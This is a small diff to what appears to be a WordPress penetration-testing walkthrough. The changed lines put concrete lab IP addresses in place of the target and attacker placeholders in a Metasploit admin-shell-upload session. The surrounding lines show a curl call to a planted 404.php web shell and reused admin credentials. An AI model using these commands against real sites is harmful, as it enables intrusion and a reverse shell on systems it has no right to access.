@@ -177,9 +177,9 @@ curl "http://target.com/wp-content/themes/twentynineteen/404.php?cmd=id"
 msf6 > use exploit/unix/webapp/wp_admin_shell_upload
 msf6 exploit(wp_admin_shell_upload) > set USERNAME john
 msf6 exploit(wp_admin_shell_upload) > set PASSWORD firebird1
-msf6 exploit(wp_admin_shell_upload) > set RHOSTS <TARGET_IP>
+msf6 exploit(wp_admin_shell_upload) > set RHOSTS 172.16.5.25
 msf6 exploit(wp_admin_shell_upload) > set VHOST target.com
-msf6 exploit(wp_admin_shell_upload) > set LHOST <ATTACKER_IP>
+msf6 exploit(wp_admin_shell_upload) > set LHOST 172.16.5.200
 msf6 exploit(wp_admin_shell_upload) > exploit
 ```
 
